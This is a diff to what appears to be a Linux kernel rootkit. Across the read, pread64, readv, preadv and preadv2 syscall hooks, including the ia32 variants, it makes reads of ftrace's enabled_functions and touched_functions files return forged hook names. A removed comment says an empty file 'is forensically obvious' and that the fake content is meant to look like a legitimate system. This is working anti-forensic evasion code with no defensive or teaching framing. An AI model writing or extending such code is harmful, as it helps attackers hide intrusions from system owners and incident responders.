@@ -222,6 +222,28 @@ static notrace ssize_t aff_cache_serve(struct file *file, char __user *buf,
     }
 }
 
+/* v8.8 (FT-F4): serve synthetic IPMODIFY hook names for enabled_functions
+ * from any read variant (read, pread64, ia32, etc.). File f_pos not used
+ * — seq position is tracked by callers differently per variant. Callers
+ * pass explicit pos (file->f_pos for read, explicit offset for pread). */
+static notrace ssize_t aff_ef_serve(struct file *file,
+                                     char __user *user_buf, size_t count)
+{
+    static const char ef_content[] =
+        "copy_from_kernel_nofault (D)\n"
+        "kallsyms_lookup (D)\n"
+        "kallsyms_on_each_symbol (D)\n"
+        "__module_address (D)\n"
+        "find_module (D)\n";
+    size_t ef_len = sizeof(ef_content) - 1;
+    loff_t pos = file->f_pos;
+    if (pos >= (loff_t)ef_len) return 0;
+    if (count > ef_len - (size_t)pos) count = ef_len - (size_t)pos;
+    if (copy_to_user(user_buf, ef_content + pos, count)) return -EFAULT;
+    return (ssize_t)count;
+}
+
+
 static notrace bool is_cgroup_pid_file(struct file *file)
 {
     const char *name;
@@ -1559,22 +1581,8 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
             return 0;
         }
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
-            /* v8.8 (FT-F4): 0-byte enabled_functions while IPMODIFY ops are
-             * active is forensically obvious. Serve our hook names with the
-             * (D) IPMODIFY marker to look like a legitimate armed system. */
-            static const char ef_content[] =
-                "copy_from_kernel_nofault (D)\n"
-                "kallsyms_lookup (D)\n"
-                "kallsyms_on_each_symbol (D)\n"
-                "__module_address (D)\n"
-                "find_module (D)\n";
-            size_t ef_len = sizeof(ef_content) - 1;
-            loff_t fpos = file->f_pos;
-            fput(file);
-            if (fpos >= (loff_t)ef_len) return 0;
-            if (count > ef_len - (size_t)fpos) count = ef_len - (size_t)fpos;
-            if (copy_to_user(user_buf, ef_content + fpos, count)) return -EFAULT;
-            return (ssize_t)count;
+            ssize_t ef_r = aff_ef_serve(file, user_buf, count);
+            fput(file); return ef_r;
         }
     }
 
@@ -1764,8 +1772,8 @@ static notrace asmlinkage ssize_t hook_read_ia32(const struct pt_regs *regs) {
             return 0;
         }
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
-            fput(file);
-            return 0;
+            ssize_t ef_r = aff_ef_serve(file, user_buf, count);
+            fput(file); return ef_r;
         }
     }
 
@@ -1909,8 +1917,8 @@ static notrace asmlinkage ssize_t hook_pread64(const struct pt_regs *regs) {
             return 0;
         }
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
-            fput(file);
-            return 0;
+            ssize_t ef_r = aff_ef_serve(file, user_buf, count);
+            fput(file); return ef_r;
         }
     }
 
@@ -1995,8 +2003,8 @@ static notrace asmlinkage ssize_t hook_pread64_ia32(const struct pt_regs *regs) 
             return 0;
         }
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
-            fput(file);
-            return 0;
+            ssize_t ef_r = aff_ef_serve(file, user_buf, count);
+            fput(file); return ef_r;
         }
     }
 
@@ -2059,8 +2067,8 @@ static notrace noinline asmlinkage ssize_t hook_preadv(const struct pt_regs *reg
 
     if (should_blank_tracefs()) {
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
-            fput(file);
-            return 0;
+            ssize_t ef_r = aff_ef_serve(file, user_buf, count);
+            fput(file); return ef_r;
         }
     }
 
@@ -2144,8 +2152,8 @@ static notrace noinline asmlinkage ssize_t hook_preadv2(const struct pt_regs *re
             return 0;
         }
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
-            fput(file);
-            return 0;
+            ssize_t ef_r = aff_ef_serve(file, user_buf, count);
+            fput(file); return ef_r;
         }
     }
 
@@ -2208,8 +2216,8 @@ static notrace noinline asmlinkage ssize_t hook_preadv_ia32(const struct pt_regs
             return 0;
         }
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
-            fput(file);
-            return 0;
+            ssize_t ef_r = aff_ef_serve(file, user_buf, count);
+            fput(file); return ef_r;
         }
     }
 
@@ -2290,8 +2298,8 @@ static notrace noinline asmlinkage ssize_t hook_preadv2_ia32(const struct pt_reg
             return 0;
         }
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
-            fput(file);
-            return 0;
+            ssize_t ef_r = aff_ef_serve(file, user_buf, count);
+            fput(file); return ef_r;
         }
     }
 
@@ -2373,8 +2381,8 @@ static notrace noinline asmlinkage ssize_t hook_readv(const struct pt_regs *regs
             return 0;
         }
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
-            fput(file);
-            return 0;
+            ssize_t ef_r = aff_ef_serve(file, user_buf, count);
+            fput(file); return ef_r;
         }
     }
 
@@ -2456,8 +2464,8 @@ static notrace noinline asmlinkage ssize_t hook_readv_ia32(const struct pt_regs 
             return 0;
         }
         if (is_enabled_functions_file(file) || is_touched_functions_file(file)) {
-            fput(file);
-            return 0;
+            ssize_t ef_r = aff_ef_serve(file, user_buf, count);
+            fput(file); return ef_r;
         }
     }
 
